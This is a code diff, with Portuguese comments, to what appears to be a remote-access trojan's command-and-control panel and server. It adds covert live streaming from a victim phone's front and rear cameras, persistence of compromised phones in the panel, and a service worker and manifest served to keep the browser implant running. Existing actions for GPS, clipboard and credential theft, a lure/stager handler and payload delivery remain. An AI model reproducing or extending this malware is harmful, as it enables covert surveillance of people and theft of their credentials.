@@ -229,7 +229,8 @@ input[type=text]:focus{border-color:#38bdf8}
     <div class="grp mob"><span>mobile &middot; ao vivo</span>
       <button data-act="m_live">tela ao vivo</button>
       <button data-act="m_shot">screenshot</button>
-      <button data-act="m_cam">c&acirc;mera</button>
+      <button data-act="m_cam">c&acirc;mera (rosto)</button>
+      <button data-act="m_camback">c&acirc;mera traseira</button>
     </div>
     <div class="grp mob"><span>mobile &middot; ataque</span>
       <button data-act="m_msg">mensagem</button>
@@ -252,7 +253,7 @@ input[type=text]:focus{border-color:#38bdf8}
 <input id="file" type="file" style="display:none">
 <script>
 const TOKEN = new URLSearchParams(location.search).get('t') || '';
-let cur = null, SESSIONS = [], liveTimer = null, liveImg = null, liveWrap = null, liveFails = 0;
+let cur = null, SESSIONS = [], liveTimer = null, liveImg = null, liveWrap = null, liveFails = 0, liveGen = 0, liveFacing = 'user';
 
 const $ = id => document.getElementById(id);
 const out = $('out');
@@ -353,6 +354,38 @@ function showErr(msg) {
   box.appendChild(btn);
 }
 
+const MOB_KEY = 'raf_mobs_v1';
+function mobCacheLoad() {
+  try { return JSON.parse(localStorage.getItem(MOB_KEY) || '[]') || []; } catch (e) { return []; }
+}
+/* celular nunca some do painel: o que ja foi visto fica guardado no
+   localStorage e continua listado (offline) mesmo se o servidor reiniciar */
+function mergeMobCache(list) {
+  const now = Math.floor(Date.now() / 1000);
+  const cache = mobCacheLoad();
+  const have = {};
+  list.forEach(s => { have[s.id] = true; });
+  const out = list.slice();
+  cache.forEach(c => {
+    if (c && c.id && !have[c.id] && c.transport === 'celular') {
+      out.push({id: c.id, addr: c.addr || '?', host: c.host || 'celular',
+                user: c.user || 'celular', os: c.os || 'navegador', admin: false,
+                ip: c.ip || '?', alive: false,
+                seen: Math.max(0, now - (c.ts || now)), transport: 'celular'});
+    }
+  });
+  const saved = {}, arr = [];
+  out.filter(s => s.transport === 'celular').forEach(s => {
+    saved[s.id] = {id: s.id, addr: s.addr, host: s.host, user: s.user, os: s.os,
+                   ip: s.ip, transport: 'celular',
+                   ts: s.alive ? now : (now - (s.seen || 0))};
+  });
+  cache.forEach(c => { if (c && c.id && !saved[c.id]) saved[c.id] = c; });
+  Object.keys(saved).forEach(k => arr.push(saved[k]));
+  try { localStorage.setItem(MOB_KEY, JSON.stringify(arr.slice(-60))); } catch (e) {}
+  return out;
+}
+
 async function refresh() {
   let j;
   try { j = await api('/api/sessions'); }
@@ -361,7 +394,7 @@ async function refresh() {
     showErr('TOKEN AUSENTE OU INVALIDO — abra com ?t=SEU_TOKEN na barra de endereco');
     return;
   }
-  SESSIONS = j.sessions;
+  SESSIONS = mergeMobCache(j.sessions);
   errShown = false;
   const box = $('sessions');
   box.textContent = '';
@@ -415,7 +448,8 @@ async function exec(op, args, label) {
 }
 
 function liveStop(msg) {
-  if (liveTimer) { clearInterval(liveTimer); liveTimer = null; }
+  liveGen++;
+  if (liveTimer) { clearInterval(liveTimer); clearTimeout(liveTimer); liveTimer = null; }
   if (liveImg) {
     if (liveImg.dataset && liveImg.dataset.url) URL.revokeObjectURL(liveImg.dataset.url);
     liveImg.remove(); liveImg = null;
@@ -463,15 +497,24 @@ function toggleLive() {
     probe.src = url;
   };
 
+  let ft = '';
+  const myGen = ++liveGen;
   const tick = async () => {
-    if (busy || !liveTimer || cur !== sid) return;
-    busy = true;
+    if (!liveTimer || cur !== sid || myGen !== liveGen) return;
     try {
       const url = '/api/frame?sid=' + encodeURIComponent(sid) +
-        (TOKEN ? '&t=' + TOKEN : '') + '&w=1100&q=60&_=' + Date.now();
+        (TOKEN ? '&t=' + TOKEN : '') +
+        '&kind=cam&facing=' + encodeURIComponent(liveFacing) +
+        (ft ? '&ft=' + encodeURIComponent(ft) : '') +
+        '&w=1280&q=65&_=' + Date.now();
       const r = await fetch(url, {cache: 'no-store'});
-      if (r.ok) {
+      if (myGen !== liveGen || cur !== sid) return;
+      if (r.status === 204) {
+        // nenhum quadro novo a tempo: o servidor segurou esperando; tenta de novo
+      } else if (r.ok) {
+        const nft = r.headers.get('X-Frame-Ts') || '';
         paint(await r.blob());
+        if (nft) ft = nft;
       } else {
         let j = null;
         try { j = await r.json(); } catch (e) {}
@@ -487,10 +530,12 @@ function toggleLive() {
         }
       }
     } catch (e) { fail(String(e)); }
-    busy = false;
+    /* encadeia: pede o proximo quadro assim que este chega; o servidor
+       segura a conexao ate sair quadro novo no celular (sem repetir JPEG) */
+    if (liveTimer && cur === sid && myGen === liveGen) liveTimer = setTimeout(tick, 15);
   };
 
-  liveTimer = setInterval(tick, 1000);
+  liveTimer = 1;
   tick();
 }
 
@@ -500,7 +545,8 @@ const ACT = {
   m_info:   () => mobExec('info', {}, 'info (celular)'),
   m_live:   () => { if (ensureMob()) toggleLive(); },
   m_shot:   () => mobExec('screenshot', {}, 'screenshot (celular)'),
-  m_cam:    () => mobExec('cam', {}, 'camera (celular)'),
+  m_cam:    () => { liveFacing = 'user'; mobExec('cam', {facing:'user'}, 'camera do rosto (celular)'); },
+  m_camback:() => { liveFacing = 'environment'; mobExec('cam', {facing:'environment'}, 'camera traseira (celular)'); },
   m_gps:    () => mobExec('gps', {}, 'gps (celular)'),
   m_clip:   () => mobExec('clip', {}, 'clipboard (celular)'),
   m_creds:  () => mobExec('creds', {}, 'creds (celular)'),
@@ -875,14 +921,42 @@ class Handler(BaseHTTPRequestHandler):
     def _json(self, obj, code=200):
         self._send(code, json.dumps(obj))
 
-    def _frame(self, sid, width=1280, quality=55):
+    def _frame(self, sid, width=1280, quality=55, kind="screen", facing="user", ft=""):
         sess = (self.app.c2.get(sid) or self.app.http.get(sid)
                 or self.app.mobile.get(sid)) if sid else None
         if not sess or not sess.alive:
             return self._json({"ok": False, "out": "session unavailable"}, 404)
+        is_mob = isinstance(sess, mobile.MobileSession)
+        facing = facing or "user"
+        def _ts():
+            if not is_mob:
+                return 0.0
+            return sess.cam_ts if kind == "cam" else sess.frame_ts
+        # trocou a camera (rosto <-> traseira): precisa chamar o celular
+        need_switch = (is_mob and kind == "cam" and facing != sess.cam_facing)
+        # painel manda ft = timestamp do ultimo quadro que ja tem; espera um
+        # quadro NOVO (long-poll curto) em vez de rebaixar o mesmo JPEG
+        if is_mob and ft and not need_switch:
+            try:
+                # margem p/ arredondamento do timestamp no header (6 casas)
+                after = float(ft) + 0.000001
+            except ValueError:
+                after = 0.0
+            if _ts() <= after:
+                try:
+                    sess.wait_frame(after, 2.5, "cam" if kind == "cam" else "screen")
+                except Exception:
+                    pass
+            if _ts() <= after:
+                return self._send(204, b"", "text/plain",
+                                  {"X-Frame-Ts": "%.6f" % _ts(),
+                                   "Cache-Control": "no-store"})
+        args = {"width": width, "quality": quality}
+        if kind == "cam":
+            args["kind"] = "cam"
+            args["facing"] = facing
         try:
-            res, data = sess.request("frame", {"width": width, "quality": quality},
-                                     timeout=15)
+            res, data = sess.request("frame", args, timeout=15)
         except Exception as exc:
             return self._json({"ok": False, "out": str(exc)}, 500)
         if not res.get("ok"):
@@ -895,7 +969,8 @@ class Handler(BaseHTTPRequestHandler):
                 data = b""
         if not data:
             return self._json({"ok": False, "out": "no frame"}, 500)
-        return self._send(200, data, "image/jpeg")
+        extra = {"X-Frame-Ts": "%.6f" % _ts(), "Cache-Control": "no-store"} if is_mob else None
+        return self._send(200, data, "image/jpeg", extra)
 
     def _lure(self):
         """Encaminha a isca (pagina, download, stager) para o servidor de entrega."""
@@ -929,6 +1004,17 @@ class Handler(BaseHTTPRequestHandler):
 
     def do_GET(self):
         path = urlparse(self.path).path
+        if path == "/m/sw.js":
+            return self._send(200, mobile.SW_JS,
+                              "application/javascript; charset=utf-8",
+                              {"Service-Worker-Allowed": "/",
+                               "Cache-Control": "no-cache"})
+        if path == "/m/manifest.webmanifest":
+            return self._send(200, mobile.MANIFEST,
+                              "application/manifest+json; charset=utf-8",
+                              {"Cache-Control": "no-cache"})
+        if path == "/m/icon.svg":
+            return self._send(200, mobile.ICON_SVG, "image/svg+xml")
         if path in ("/m", "/v"):
             q = parse_qs(urlparse(self.path).query)
             k = (q.get("k", [None])[0] or "")
@@ -959,8 +1045,13 @@ class Handler(BaseHTTPRequestHandler):
                 qq = int(q.get("q", ["55"])[0])
             except ValueError:
                 qq = 55
+            kind = q.get("kind", ["screen"])[0]
+            if kind not in ("cam", "screen"):
+                kind = "screen"
             return self._frame(q.get("sid", [None])[0],
-                               max(240, min(w, 1920)), max(10, min(qq, 90)))
+                               max(240, min(w, 1920)), max(10, min(qq, 90)),
+                               kind, q.get("facing", ["user"])[0] or "user",
+                               q.get("ft", [""])[0])
         if path == "/exe":
             # o painel tambem entrega o payload: daqui voce leva o exe pro outro PC
             full = getattr(self.app, "exe_path", "")
